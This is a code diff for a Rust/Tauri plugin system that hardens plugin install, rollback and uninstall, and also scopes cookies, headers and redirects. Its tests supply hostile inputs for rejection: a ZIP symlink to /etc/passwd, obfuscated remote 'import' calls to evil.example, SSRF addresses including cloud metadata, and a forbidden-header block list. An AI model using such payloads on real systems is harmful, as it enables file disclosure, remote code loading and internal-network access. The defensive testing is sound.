-pub fn plugin_install_zip(app: AppHandle, bytes: Vec<u8>) -> Result<SourceManifest, String> {
-    let root = plugins_root(&app)?;
-    install_zip_into_root(&root, bytes)
-}
-
-fn rollback_in_root(root: &Path, plugin_id: &str) -> Result<SourceManifest, String> {
+fn rollback_in_root_checked(
+    root: &Path,
+    secrets_dir: Option<&Path>,
+    plugin_id: &str,
+    app_version: Option<&str>,
+    platform: Option<&str>,
+) -> Result<SourceManifest, String> {
     if !is_valid_plugin_id(plugin_id) {
         return Err("invalid_plugin_id".into());
     }
+    let _lifecycle_guard = LIFECYCLE_LOCK
+        .lock()
+        .map_err(|_| "lifecycle_lock_error".to_owned())?;
     let dest = root.join(plugin_id);
     let backup = root.join(format!("{plugin_id}.bak"));
     if !backup.is_dir() {
         return Err("plugin_backup_missing".into());
     }
     let manifest = read_manifest_from_dir(&backup)?;
-    if dest.exists() {
-        fs::remove_dir_all(&dest).map_err(|e| e.to_string())?;
+    if manifest.id != plugin_id {
+        return Err("invalid_plugin_id".into());
     }
-    fs::rename(&backup, &dest).map_err(|e| e.to_string())?;
+    read_and_validate_entry_file(&backup.join(&manifest.entry))?;
+    if let (Some(ver), Some(plat)) = (app_version, platform) {
+        check_manifest_compatibility(&manifest, ver, plat)?;
+    }
+    let old_tmp = root.join(format!(".staging-rollback-{}", uuid::Uuid::new_v4()));
+    let moved_dest = if dest.exists() {
+        fs::rename(&dest, &old_tmp).map_err(|e| e.to_string())?;
+        true
+    } else {
+        false
+    };
+    if let Err(err) = fs::rename(&backup, &dest) {
+        if moved_dest {
+            let _ = fs::rename(&old_tmp, &dest);
+        }
+        return Err(err.to_string());
+    }
+    if moved_dest {
+        let _ = fs::remove_dir_all(&old_tmp);
+    }
+    if let Some(dir) = secrets_dir {
+        reconcile_vault_for_manifest(dir, &manifest)?;
+    }
     Ok(manifest)
+}
+
+#[cfg(test)]
+fn rollback_in_root(root: &Path, plugin_id: &str) -> Result<SourceManifest, String> {
+    rollback_in_root_checked(root, None, plugin_id, None, None)
 }
 
 #[tauri::command]
 pub fn plugin_rollback(app: AppHandle, plugin_id: String) -> Result<SourceManifest, String> {
+    crate::plugin_secrets::close_plugin_login_window(&app, &plugin_id);
     let root = plugins_root(&app)?;
-    rollback_in_root(&root, &plugin_id)
+    let secrets_dir = crate::plugin_secrets::secrets_root(&app)?;
+    let app_version = app.package_info().version.to_string();
+    rollback_in_root_checked(
+        &root,
+        Some(&secrets_dir),
+        &plugin_id,
+        Some(&app_version),
+        Some(current_plugin_platform()),
+    )
+}
+
+/// Remove orphaned staging directories and temporary secret files left behind by
+/// an interrupted install, rollback, vault write, or browser cookie import.
+fn prune_orphan_plugin_temp_files_in(plugins_dir: &Path, secrets_dir: &Path) -> Result<(), String> {
+    if plugins_dir.is_dir() {
+        for entry in fs::read_dir(plugins_dir).map_err(|e| e.to_string())? {
+            let entry = entry.map_err(|e| e.to_string())?;
+            let name = entry.file_name().to_string_lossy().into_owned();
+            if name.starts_with(".staging-") {
+                let path = entry.path();
+                if path.is_dir() {
+                    let _ = fs::remove_dir_all(&path);
+                } else {
+                    let _ = fs::remove_file(&path);
+                }
+            }
+        }
+    }
+    if secrets_dir.is_dir() {
+        for entry in fs::read_dir(secrets_dir).map_err(|e| e.to_string())? {
+            let entry = entry.map_err(|e| e.to_string())?;
+            let name = entry.file_name().to_string_lossy().into_owned();
+            let is_temp =
+                name.starts_with(".tmp-") || (name.starts_with(".browser-") && name.ends_with(".tmp"));
+            if is_temp {
+                let path = entry.path();
+                if path.is_dir() {
+                    let _ = fs::remove_dir_all(&path);
+                } else {
+                    let _ = fs::remove_file(&path);
+                }
+            }
+        }
+    }
+    Ok(())
+}
+
+pub fn prune_orphan_plugin_temp_files(app: &AppHandle) -> Result<(), String> {
+    let plugins_dir = plugins_root(app)?;
+    let secrets_dir = crate::plugin_secrets::secrets_root(app)?;
+    prune_orphan_plugin_temp_files_in(&plugins_dir, &secrets_dir)
 }
 
 #[derive(Clone, Debug, Deserialize)]
@@ -674,7 +1249,20 @@ pub struct PluginHttpResponse {
 fn is_forbidden_plugin_header(name: &str) -> bool {
     matches!(
         name.to_ascii_lowercase().as_str(),
-        "host" | "cookie" | "authorization" | "proxy-authorization" | "content-length" | "origin" | "referer"
+        "host"
+            | "cookie"
+            | "cookie2"
+            | "authorization"
+            | "proxy-authorization"
+            | "content-length"
+            | "origin"
+            | "referer"
+            | "transfer-encoding"
+            | "connection"
+            | "keep-alive"
+            | "upgrade"
+            | "te"
+            | "trailer"
     )
 }
 
@@ -707,11 +1295,7 @@ pub fn plugin_read_entry(app: AppHandle, plugin_id: String) -> Result<String, St
     let manifest = read_installed_manifest(&app, &plugin_id)?;
     let root = plugins_root(&app)?;
     let entry_path = resolve_plugin_file(&root, &plugin_id, &manifest.entry)?;
-    let meta = fs::metadata(&entry_path).map_err(|_| "missing_plugin_entry".to_owned())?;
-    if !meta.is_file() || meta.len() as usize > MAX_PLUGIN_ENTRY_BYTES {
-        return Err("invalid_plugin_entry".into());
-    }
-    fs::read_to_string(&entry_path).map_err(|_| "invalid_plugin_entry".to_owned())
+    read_and_validate_entry_file(&entry_path)
 }
 
 #[tauri::command]
@@ -730,11 +1314,19 @@ pub async fn plugin_http_fetch(
         "HEAD" => Method::HEAD,
         _ => return Err("method_not_allowed".into()),
     };
-    if let Some(auth) = &request.auth {
+    let normalized_auth_origin = if let Some(auth) = &request.auth {
         if auth.kind != "sapisidhash" || !should_inject_cookie(&request.url, &auth.origin) {
             return Err("invalid_auth_origin".into());
         }
-    }
+        let parsed_origin =
+            Url::parse(&auth.origin).map_err(|_| "invalid_auth_origin".to_owned())?;
+        if parsed_origin.scheme() != "https" {
+            return Err("invalid_auth_origin".into());
+        }
+        Some(parsed_origin.origin().ascii_serialization())
+    } else {
+        None
+    };
     let timeout_secs = request
         .timeout_ms
         .unwrap_or(15_000)
@@ -759,9 +1351,16 @@ pub async fn plugin_http_fetch(
             headers.insert(reqwest::header::COOKIE, value);
         }
     }
-    if let Some(auth) = &request.auth {
+    for (k, v) in
+        crate::plugin_secrets::headers_for_request(&secrets_dir, &plugin_id, &request.url)
+    {
+        if let (Ok(name), Ok(value)) = (HeaderName::from_bytes(k.as_bytes()), HeaderValue::from_str(&v)) {
+            headers.insert(name, value);
+        }
+    }
+    if let Some(ref origin) = normalized_auth_origin {
         let Some(sapisid) =
-            crate::plugin_secrets::sapisid_for_origin(&secrets_dir, &plugin_id, &auth.origin)
+            crate::plugin_secrets::sapisid_for_origin(&secrets_dir, &plugin_id, origin)
         else {
             return Err("auth_required".into());
         };
@@ -769,11 +1368,11 @@ pub async fn plugin_http_fetch(
             .duration_since(std::time::UNIX_EPOCH)
             .map_err(|_| "network".to_owned())?
             .as_secs();
-        let sig = compute_sapisidhash(&sapisid, &auth.origin, ts);
+        let sig = compute_sapisidhash(&sapisid, origin, ts);
         if let Ok(value) = HeaderValue::from_str(&sig) {
             headers.insert(reqwest::header::AUTHORIZATION, value);
         }
-        if let Ok(origin_value) = HeaderValue::from_str(&auth.origin) {
+        if let Ok(origin_value) = HeaderValue::from_str(origin) {
             headers.insert(reqwest::header::ORIGIN, origin_value);
         }
     }
@@ -806,7 +1405,13 @@ pub async fn plugin_http_fetch(
             resp_headers.insert(name.as_str().to_ascii_lowercase(), text.to_owned());
         }
     }
-    if !set_cookies.is_empty() {
+    if !set_cookies.is_empty()
+        && crate::plugin_secrets::should_persist_response_set_cookies(
+            &secrets_dir,
+            &plugin_id,
+            &manifest,
+        )
+    {
         let _ = crate::plugin_secrets::merge_origin_set_cookies(
             &secrets_dir,
             &plugin_id,
@@ -838,26 +1443,10 @@ fn is_allowed_asset_mime(mime: &str) -> bool {
 }
 
 fn is_safe_download_redirect(target: &Url, manifest: &SourceManifest) -> bool {
-    if target.scheme() != "https" || !target.username().is_empty() || target.password().is_some() {
-        return false;
-    }
-    let Some(host) = target.host_str() else {
-        return false;
-    };
-    let lower = host.to_ascii_lowercase();
-    if lower == "localhost" || lower.ends_with(".local") {
-        return false;
-    }
-    let stripped = lower.trim_start_matches('[').trim_end_matches(']');
-    if let Ok(ip) = stripped.parse::<IpAddr>() {
-        if is_blocked_ip(ip) {
-            return false;
-        }
-    }
     // Book download mirrors often redirect to dedicated CDN/file hosts; still allow only
-    // non-private HTTPS targets and NEVER send cookies to a redirected origin unless exact match.
+    // non-private HTTPS targets and NEVER send cookies to a redirected origin unless allowed & exact match.
     let _ = manifest;
-    true
+    is_safe_public_https_url(target)
 }
 
 /// Fetch a bounded cover/thumbnail image declared under `manifest.asset_domains`.
@@ -931,27 +1520,47 @@ pub async fn plugin_download_file(
         .map_err(|_| "network".to_owned())?;
 
     let mut current = Url::parse(&url).map_err(|_| "invalid_response".to_owned())?;
+    let initial_origin = current.origin();
+    let initial_referer = format!("{}/", initial_origin.ascii_serialization());
     let custom_headers = headers.unwrap_or_default();
 
     for hop in 0..=MAX_PLUGIN_DOWNLOAD_REDIRECTS {
         let mut req_headers = HeaderMap::new();
-        for (k, v) in &custom_headers {
-            if is_forbidden_plugin_header(k) {
-                continue;
+        if current.origin() == initial_origin {
+            for (k, v) in &custom_headers {
+                if is_forbidden_plugin_header(k) {
+                    continue;
+                }
+                if let (Ok(name), Ok(val)) =
+                    (HeaderName::from_bytes(k.as_bytes()), HeaderValue::from_str(v))
+                {
+                    req_headers.insert(name, val);
+                }
             }
-            if let (Ok(name), Ok(val)) =
-                (HeaderName::from_bytes(k.as_bytes()), HeaderValue::from_str(v))
-            {
-                req_headers.insert(name, val);
+            if let Ok(val) = HeaderValue::from_str(&initial_referer) {
+                req_headers.insert(reqwest::header::REFERER, val);
             }
         }
-        if let Some(cookie_header) = crate::plugin_secrets::cookie_header_for_request(
-            &secrets_dir,
-            &plugin_id,
-            current.as_str(),
-        ) {
-            if let Ok(val) = HeaderValue::from_str(&cookie_header) {
-                req_headers.insert(reqwest::header::COOKIE, val);
+        if is_https_url_allowed(current.as_str(), &manifest.domains) {
+            if let Some(cookie_header) = crate::plugin_secrets::cookie_header_for_request(
+                &secrets_dir,
+                &plugin_id,
+                current.as_str(),
+            ) {
+                if let Ok(val) = HeaderValue::from_str(&cookie_header) {
+                    req_headers.insert(reqwest::header::COOKIE, val);
+                }
+            }
+            for (k, v) in crate::plugin_secrets::headers_for_request(
+                &secrets_dir,
+                &plugin_id,
+                current.as_str(),
+            ) {
+                if let (Ok(name), Ok(val)) =
+                    (HeaderName::from_bytes(k.as_bytes()), HeaderValue::from_str(&v))
+                {
+                    req_headers.insert(name, val);
+                }
             }
         }
         let mut response = client
@@ -995,6 +1604,15 @@ pub async fn plugin_download_file(
             return Err("rate_limited".into());
         }
         if !response.status().is_success() {
+            return Err("file_unavailable".into());
+        }
+        let mime = response
+            .headers()
+            .get(reqwest::header::CONTENT_TYPE)
+            .and_then(|v| v.to_str().ok())
+            .unwrap_or("")
+            .to_ascii_lowercase();
+        if mime.contains("text/html") || mime.contains("application/json") {
             return Err("file_unavailable".into());
         }
         if response
@@ -1047,8 +1665,32 @@ pub async fn plugin_storage_set(
     if value.len() > MAX_PLUGIN_KV_VALUE_BYTES {
         return Err("plugin_storage_value_too_large".into());
     }
+    let _ = read_installed_manifest(&app, &plugin_id)?;
     let scoped = plugin_kv_key(&plugin_id, &key)?;
+    let start = format!("plugin:{plugin_id}:");
+    let end = format!("plugin:{plugin_id};");
     crate::db::with_db(&app, move |conn| {
+        let exists = conn
+            .query_row(
+                "SELECT 1 FROM kv WHERE key = ?1",
+                params![scoped],
+                |_| Ok(true),
+            )
+            .optional()
+            .map_err(|e| e.to_string())?
+            .unwrap_or(false);
+        if !exists {
+            let count: i64 = conn
+                .query_row(
+                    "SELECT COUNT(*) FROM kv WHERE key >= ?1 AND key < ?2",
+                    params![start, end],
+                    |row| row.get(0),
+                )
+                .map_err(|e| e.to_string())?;
+            if count >= MAX_PLUGIN_KV_KEYS {
+                return Err("plugin_storage_quota_exceeded".into());
+            }
+        }
         conn.execute(
             "INSERT OR REPLACE INTO kv (key, value) VALUES (?1, ?2)",
             params![scoped, value],
@@ -1083,28 +1725,45 @@ pub async fn plugin_uninstall(
     if !is_valid_plugin_id(&plugin_id) {
         return Err("invalid_plugin_id".into());
     }
-    let root = plugins_root(&app)?;
-    let dest = root.join(&plugin_id);
-    let backup = root.join(format!("{plugin_id}.bak"));
-    if dest.exists() {
-        fs::remove_dir_all(&dest).map_err(|e| e.to_string())?;
-    }
-    if backup.exists() {
-        fs::remove_dir_all(&backup).map_err(|e| e.to_string())?;
-    }
-    if clear_auth.unwrap_or(false) {
-        let secrets_dir = crate::plugin_secrets::secrets_root(&app)?;
-        crate::plugin_secrets::clear_plugin_secrets(&secrets_dir, &plugin_id)?;
+    crate::plugin_secrets::close_plugin_login_window(&app, &plugin_id);
+    let should_clear_auth = clear_auth.unwrap_or(false);
+    {
+        let _lifecycle_guard = LIFECYCLE_LOCK
+            .lock()
+            .map_err(|_| "lifecycle_lock_error".to_owned())?;
+        let root = plugins_root(&app)?;
+        let dest = root.join(&plugin_id);
+        let backup = root.join(format!("{plugin_id}.bak"));
+        if dest.exists() {
+            fs::remove_dir_all(&dest).map_err(|e| e.to_string())?;
+        }
+        if backup.exists() {
+            fs::remove_dir_all(&backup).map_err(|e| e.to_string())?;
+        }
+        if should_clear_auth {
+            let secrets_dir = crate::plugin_secrets::secrets_root(&app)?;
+            crate::plugin_secrets::clear_plugin_secrets(&secrets_dir, &plugin_id)?;
+        }
     }
     let start = format!("plugin:{plugin_id}:");
     let end = format!("plugin:{plugin_id};");
+    let session_key = format!("plugin:{plugin_id}:__session");
     crate::db::with_db(&app, move |conn| {
-        conn.execute(
-            "DELETE FROM kv WHERE key >= ?1 AND key < ?2",
-            params![start, end],
-        )
-        .map(|_| ())
-        .map_err(|e| e.to_string())
+        if should_clear_auth {
+            conn.execute(
+                "DELETE FROM kv WHERE key >= ?1 AND key < ?2",
+                params![start, end],
+            )
+            .map(|_| ())
+            .map_err(|e| e.to_string())
+        } else {
+            conn.execute(
+                "DELETE FROM kv WHERE key >= ?1 AND key < ?2 AND key != ?3",
+                params![start, end, session_key],
+            )
+            .map(|_| ())
+            .map_err(|e| e.to_string())
+        }
     })
     .await
 }
@@ -1112,6 +1771,38 @@ pub async fn plugin_uninstall(
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    /// Shared with `src/core/plugins/sourceProtocol.test.mjs` so the TS packer/registry
+    /// validator and this install-time validator can never drift apart.
+    #[test]
+    fn manifest_validation_matches_shared_fixture_cases() {
+        let fixture: Value = serde_json::from_str(include_str!(
+            "../../src/core/plugins/fixtures/manifest-cases.json"
+        ))
+        .expect("fixture json");
+        let base = fixture["base"].as_object().expect("base object").clone();
+        let mut mismatches = Vec::new();
+        for case in fixture["cases"].as_array().expect("cases array") {
+            let name = case["name"].as_str().unwrap_or("?");
+            let expected = case["valid"].as_bool().expect("valid flag");
+            let mut manifest = base.clone();
+            for (key, value) in case["patch"].as_object().expect("patch object") {
+                if value.is_null() {
+                    manifest.remove(key);
+                } else {
+                    manifest.insert(key.clone(), value.clone());
+                }
+            }
+            let actual = serde_json::from_value::<SourceManifest>(Value::Object(manifest))
+                .map_err(|e| e.to_string())
+                .and_then(validate_manifest)
+                .is_ok();
+            if actual != expected {
+                mismatches.push(format!("{name}: expected valid={expected}, got valid={actual}"));
+            }
+        }
+        assert!(mismatches.is_empty(), "{mismatches:#?}");
+    }
 
     #[test]
     fn validates_https_domain_allowlist_and_blocks_ssrf() {
@@ -1125,6 +1816,17 @@ mod tests {
         assert!(!is_https_url_allowed("https://127.0.0.1/latest", &all));
         assert!(!is_https_url_allowed("https://localhost/admin", &all));
         assert!(!is_https_url_allowed("https://169.254.169.254/meta", &all));
+
+        for blocked in [
+            "http://example.com/plugin.plipx",
+            "https://user:pass@example.com/plugin.plipx",
+            "https://localhost./plugin.plipx",
+            "https://127.0.0.1/plugin.plipx",
+            "https://[::1]/plugin.plipx",
+        ] {
+            assert!(!is_safe_public_https_url(&Url::parse(blocked).unwrap()), "expected blocked: {blocked}");
+        }
+        assert!(is_safe_public_https_url(&Url::parse("https://example.com/plugins/registry.json").unwrap()));
     }
 
     #[test]
@@ -1160,9 +1862,9 @@ mod tests {
         );
         assert!(plugin_kv_key("../bad", "k").is_err());
         assert!(plugin_kv_key("plip.zlib", "bad key/with slash").is_err());
-        assert!(is_forbidden_plugin_header("Cookie"));
-        assert!(is_forbidden_plugin_header("Authorization"));
-        assert!(is_forbidden_plugin_header("Host"));
+        for forbidden in ["Cookie", "Cookie2", "Authorization", "Host", "Transfer-Encoding", "Connection", "TE"] {
+            assert!(is_forbidden_plugin_header(forbidden), "should forbid: {forbidden}");
+        }
         assert!(!is_forbidden_plugin_header("Accept-Language"));
     }
 
@@ -1205,7 +1907,7 @@ mod tests {
         .to_string();
         let v1_zip = build_zip(&[("manifest.json", &v1_manifest), ("index.js", "module.exports = { v: 1 };")]);
         assert_eq!(install_zip_into_root(&root, v1_zip).unwrap().version, "1.0.0");
-        assert_eq!(list_plugins_in_root(&root).unwrap()[0].has_backup, false);
+        assert!(!list_plugins_in_root(&root).unwrap()[0].has_backup);
 
         let v2_manifest = v1_manifest.replace("1.0.0", "1.1.0");
         let v2_zip = build_zip(&[("manifest.json", &v2_manifest), ("index.js", "module.exports = { v: 2 };")]);
@@ -1213,11 +1915,11 @@ mod tests {
         let listed = list_plugins_in_root(&root).unwrap();
         assert_eq!(listed.len(), 1);
         assert_eq!(listed[0].manifest.version, "1.1.0");
-        assert_eq!(listed[0].has_backup, true);
+        assert!(listed[0].has_backup);
 
         let rolled = rollback_in_root(&root, "plip.zlib").unwrap();
         assert_eq!(rolled.version, "1.0.0");
-        assert_eq!(list_plugins_in_root(&root).unwrap()[0].has_backup, false);
+        assert!(!list_plugins_in_root(&root).unwrap()[0].has_backup);
         assert!(fs::read_to_string(root.join("plip.zlib/index.js")).unwrap().contains("v: 1"));
     }
 
@@ -1280,82 +1982,140 @@ mod tests {
         let expected = sha256_hex(&archive);
 
         assert_eq!(
-            stage_bytes(&state, archive.clone(), Some("0000deadbeef")).unwrap_err(),
+            stage_bytes(&state, archive.clone(), Some("0000deadbeef"), "1.0.2", "desktop").unwrap_err(),
             "sha256_mismatch"
         );
-        let preview = stage_bytes(&state, archive, Some(&expected)).unwrap();
+        let preview = stage_bytes(&state, archive, Some(&expected), "1.0.2", "desktop").unwrap();
         assert_eq!(preview.manifest.id, "plip.zlib");
         assert_eq!(preview.sha256, expected);
 
         let dir = tempfile::tempdir().unwrap();
         let root = dir.path().join("plugins");
-        let staged_bytes = state.staged.lock().unwrap().remove(&preview.stage_id).unwrap();
+        let staged_bytes = state
+            .staged
+            .lock()
+            .unwrap()
+            .entries
+            .remove(&preview.stage_id)
+            .unwrap()
+            .bytes;
         let installed = install_zip_into_root(&root, staged_bytes).unwrap();
         assert_eq!(installed.id, "plip.zlib");
     }
 
     #[test]
-    fn validates_manifest_error_branches_and_ssrf_url_guards() {
-        let valid = SourceManifest {
-            id: "plip.sample".into(),
-            name: "Sample".into(),
-            version: "1.0.0".into(),
-            min_app_version: "1.0.2".into(),
-            platforms: vec!["desktop".into()],
-            capabilities: vec!["book-search".into()],
-            domains: vec!["example.com".into()],
-            asset_domains: vec!["*.cdn.example.com".into()],
-            url_match_patterns: vec![],
-            auth: None,
-            entry: "index.js".into(),
-            locales: HashMap::new(),
+    fn rejects_zip_toctou_duplicates_symlinks_and_oversize_entry() {
+        let manifest_json = serde_json::json!({
+            "id": "plip.test",
+            "name": "Test",
+            "version": "1.0.0",
+            "minAppVersion": "1.0.2",
+            "platforms": ["desktop"],
+            "capabilities": ["book-search"],
+            "domains": ["example.com"],
+            "entry": "index.js"
+        })
+        .to_string();
+
+        // Case-insensitive duplicate path (manifest.json + MANIFEST.JSON) must be rejected.
+        let dup_zip = build_zip(&[
+            ("manifest.json", &manifest_json),
+            ("MANIFEST.JSON", &manifest_json),
+            ("index.js", "module.exports = {};"),
+        ]);
+        assert_eq!(inspect_zip_manifest(&dup_zip).unwrap_err(), "duplicate_plugin_path");
+        let dir = tempfile::tempdir().unwrap();
+        assert_eq!(install_zip_into_root(dir.path(), dup_zip).unwrap_err(), "duplicate_plugin_path");
+
+        // ZIP symlink entry must be rejected during both inspection and extraction.
+        let symlink_zip = {
+            use std::io::Write;
+            let mut cursor = Cursor::new(Vec::new());
+            {
+                let mut writer = zip::ZipWriter::new(&mut cursor);
+                let opts = zip::write::SimpleFileOptions::default();
+                writer.start_file("manifest.json", opts).unwrap();
+                writer.write_all(manifest_json.as_bytes()).unwrap();
+                writer.add_symlink("index.js", "/etc/passwd", opts).unwrap();
+                writer.finish().unwrap();
+            }
+            cursor.into_inner()
         };
-        assert!(validate_manifest(valid.clone()).is_ok());
+        assert_eq!(inspect_zip_manifest(&symlink_zip).unwrap_err(), "invalid_plugin_archive");
+        assert_eq!(install_zip_into_root(dir.path(), symlink_zip).unwrap_err(), "invalid_plugin_archive");
 
-        let mut bad = valid.clone();
-        bad.id = "../escape".into();
-        assert_eq!(validate_manifest(bad).unwrap_err(), "invalid_plugin_id");
+        // Entry file exceeding MAX_PLUGIN_ENTRY_BYTES must be rejected during inspection.
+        let huge_entry = "a".repeat(MAX_PLUGIN_ENTRY_BYTES + 1);
+        let huge_zip = build_zip(&[("manifest.json", &manifest_json), ("index.js", &huge_entry)]);
+        assert_eq!(inspect_zip_manifest(&huge_zip).unwrap_err(), "invalid_plugin_entry");
+    }
 
-        let mut bad = valid.clone();
-        bad.version = "1.0".into();
-        assert_eq!(validate_manifest(bad).unwrap_err(), "invalid_plugin_version");
+    #[test]
+    fn rollback_prunes_removed_domains_and_cleanup_removes_orphan_temps() {
+        let dir = tempfile::tempdir().unwrap();
+        let plugins_dir = dir.path().join("plugins");
+        let secrets_dir = dir.path().join("plugins-secrets");
 
-        let mut bad = valid.clone();
-        bad.capabilities = vec!["shell-exec".into()];
-        assert_eq!(validate_manifest(bad).unwrap_err(), "invalid_plugin_capabilities");
+        let v1_manifest = serde_json::json!({
+            "id": "plip.roll",
+            "name": "Roll",
+            "version": "1.0.0",
+            "minAppVersion": "1.0.0",
+            "platforms": ["desktop"],
+            "capabilities": ["book-search"],
+            "domains": ["old.example.com"],
+            "auth": { "type": "form", "fields": [{ "name": "email", "type": "email", "label": "Email" }] },
+            "entry": "index.js"
+        })
+        .to_string();
+        let v2_manifest = serde_json::json!({
+            "id": "plip.roll",
+            "name": "Roll",
+            "version": "2.0.0",
+            "minAppVersion": "1.0.0",
+            "platforms": ["desktop"],
+            "capabilities": ["book-search"],
+            "domains": ["old.example.com", "extra.example.com"],
+            "auth": { "type": "form", "fields": [{ "name": "email", "type": "email", "label": "Email" }] },
+            "entry": "index.js"
+        })
+        .to_string();
+        install_zip_into_root(&plugins_dir, build_zip(&[("manifest.json", &v1_manifest), ("index.js", "v1")])).unwrap();
+        install_zip_into_root(&plugins_dir, build_zip(&[("manifest.json", &v2_manifest), ("index.js", "v2")])).unwrap();
 
-        let mut bad = valid.clone();
-        bad.platforms = vec!["dos".into()];
-        assert_eq!(validate_manifest(bad).unwrap_err(), "invalid_plugin_platforms");
+        let mut cookies = std::collections::BTreeMap::new();
+        cookies.insert("sid".to_owned(), "tok".to_owned());
+        crate::plugin_secrets::store_origin_credentials(
+            &secrets_dir,
+            "plip.roll",
+            &["https://old.example.com".to_owned(), "https://extra.example.com".to_owned()],
+            &cookies,
+            &std::collections::BTreeMap::new(),
+        )
+        .unwrap();
 
-        let mut bad = valid.clone();
-        bad.domains = vec!["*".into()];
-        assert_eq!(validate_manifest(bad).unwrap_err(), "invalid_plugin_domains");
+        let rolled = rollback_in_root_checked(
+            &plugins_dir,
+            Some(&secrets_dir),
+            "plip.roll",
+            Some("1.0.2"),
+            Some("desktop"),
+        )
+        .unwrap();
+        assert_eq!(rolled.version, "1.0.0");
+        assert!(crate::plugin_secrets::cookie_header_for_request(&secrets_dir, "plip.roll", "https://old.example.com/").is_some());
+        assert!(crate::plugin_secrets::cookie_header_for_request(&secrets_dir, "plip.roll", "https://extra.example.com/").is_none());
 
-        let mut bad = valid.clone();
-        bad.asset_domains = vec!["localhost".into()];
-        assert_eq!(validate_manifest(bad).unwrap_err(), "invalid_plugin_asset_domains");
-
-        let mut bad = valid;
-        bad.entry = "../index.js".into();
-        assert_eq!(validate_manifest(bad).unwrap_err(), "invalid_plugin_entry");
-
-        for blocked in [
-            "http://example.com/plugin.plipx",
-            "https://user:pass@example.com/plugin.plipx",
-            "https://localhost/plugin.plipx",
-            "https://service.local/plugin.plipx",
-            "https://10.0.0.1/plugin.plipx",
-            "https://100.64.0.1/plugin.plipx",
-            "https://169.254.169.254/latest",
-            "https://[::1]/plugin.plipx",
-            "https://[fc00::1]/plugin.plipx",
-            "https://[::ffff:127.0.0.1]/plugin.plipx",
-        ] {
-            let parsed = Url::parse(blocked).unwrap();
-            assert!(!is_safe_public_https_url(&parsed), "expected blocked: {blocked}");
-        }
-        assert!(is_safe_public_https_url(&Url::parse("https://plip.ycheung.cn/plugins/registry.json").unwrap()));
+        // Orphan temp files cleanup removes only temp artifacts and preserves real data.
+        fs::create_dir_all(plugins_dir.join(".staging-deadbeef")).unwrap();
+        fs::write(secrets_dir.join(".tmp-orphan"), b"x").unwrap();
+        fs::write(secrets_dir.join(".browser-chrome-123.tmp"), b"y").unwrap();
+        prune_orphan_plugin_temp_files_in(&plugins_dir, &secrets_dir).unwrap();
+        assert!(!plugins_dir.join(".staging-deadbeef").exists());
+        assert!(!secrets_dir.join(".tmp-orphan").exists());
+        assert!(!secrets_dir.join(".browser-chrome-123.tmp").exists());
+        assert!(plugins_dir.join("plip.roll").is_dir());
+        assert!(crate::plugin_secrets::has_origin_cookies(&secrets_dir, "plip.roll"));
     }
 
     #[test]
@@ -1384,15 +2144,147 @@ mod tests {
         let valid_manifest = manifest_json.replace("missing.js", "index.js");
         let valid_zip = build_zip(&[("manifest.json", &valid_manifest), ("index.js", "module.exports = {};")]);
         let state = PluginStagingState::default();
+        let mut stage_ids = Vec::new();
         for _ in 0..=MAX_STAGED_ARCHIVES {
-            stage_bytes(&state, valid_zip.clone(), None).unwrap();
+            let p = stage_bytes(&state, valid_zip.clone(), None, "1.0.2", "desktop").unwrap();
+            stage_ids.push(p.stage_id);
         }
-        assert_eq!(state.staged.lock().unwrap().len(), 1);
+        {
+            let guard = state.staged.lock().unwrap();
+            assert_eq!(guard.entries.len(), MAX_STAGED_ARCHIVES);
+            assert!(!guard.entries.contains_key(&stage_ids[0]), "oldest entry should be evicted");
+            for kept in &stage_ids[1..] {
+                assert!(guard.entries.contains_key(kept), "newer entries should be preserved");
+            }
+        }
+        assert_eq!(
+            stage_bytes(&state, valid_zip.clone(), None, "1.0.1", "desktop").unwrap_err(),
+            "app_version_too_old"
+        );
+        assert_eq!(
+            stage_bytes(&state, valid_zip, None, "1.0.2", "ios").unwrap_err(),
+            "unsupported_platform"
+        );
 
         let dir = tempfile::tempdir().unwrap();
         assert_eq!(
             rollback_in_root(dir.path(), "plip.test").unwrap_err(),
             "plugin_backup_missing"
         );
+    }
+
+    #[test]
+    fn rejects_forbidden_import_syntax_and_non_utf8_entry_at_stage_and_install() {
+        for forbidden in [
+            "import('https://evil.example/x.js')",
+            "const p = import ( url );",
+            "x = import/* c */('a')",
+            "x = import // c\n('a')",
+            "x = import // c\r('a')",
+            "x = import // c\u{2028}('a')",
+            "x = import // c\u{2029}('a')",
+            "x = import<!-- c\n('a')",
+            "x = import<!-- c\r('a')",
+            "x = import\n--> c\n('a')",
+            "({...import('https://evil.example/x.js')})",
+            "[...import('https://evil.example/x.js')]",
+            "fn(...import('https://evil.example/x.js'))",
+            "const s = 'import/*'; import('https://evil.example/x.js')",
+            "const u = import.meta.url;",
+        ] {
+            assert!(has_forbidden_import_syntax(forbidden), "should reject: {forbidden}");
+        }
+        for allowed in [
+            "obj.import(1); obj?.import(2); const importer = 2; reimport(3);",
+            "module.exports = { search() { return 1; } };",
+            include_str!("../../src/plugins/zlib/source-package/index.js"),
+            include_str!("../../src/plugins/youtube/source-package/index.js"),
+        ] {
+            assert!(!has_forbidden_import_syntax(allowed), "should allow valid script");
+        }
+
+        // Verify vault reconciliation prunes removed domains and clears secrets when auth becomes none.
+        let vault_dir = tempfile::tempdir().unwrap();
+        crate::plugin_secrets::merge_origin_set_cookies(
+            vault_dir.path(),
+            "plip.rec",
+            "https://keep.example.com/",
+            &["SID=1; Path=/".to_owned()],
+        )
+        .unwrap();
+        crate::plugin_secrets::merge_origin_set_cookies(
+            vault_dir.path(),
+            "plip.rec",
+            "https://drop.example.com/",
+            &["SID=2; Path=/".to_owned()],
+        )
+        .unwrap();
+        let shrunk = SourceManifest {
+            id: "plip.rec".into(),
+            name: "Rec".into(),
+            version: "1.1.0".into(),
+            min_app_version: "1.0.2".into(),
+            platforms: vec!["desktop".into()],
+            capabilities: vec!["book-search".into()],
+            domains: vec!["keep.example.com".into()],
+            asset_domains: vec![],
+            url_match_patterns: vec![],
+            auth: Some(serde_json::json!({ "type": "form", "fields": [] })),
+            entry: "index.js".into(),
+            locales: Default::default(),
+        };
+        reconcile_vault_for_manifest(vault_dir.path(), &shrunk).unwrap();
+        assert!(crate::plugin_secrets::cookie_header_for_request(
+            vault_dir.path(),
+            "plip.rec",
+            "https://keep.example.com/",
+        )
+        .is_some());
+        assert!(crate::plugin_secrets::cookie_header_for_request(
+            vault_dir.path(),
+            "plip.rec",
+            "https://drop.example.com/",
+        )
+        .is_none());
+        let no_auth = SourceManifest {
+            auth: Some(serde_json::json!({ "type": "none" })),
+            ..shrunk
+        };
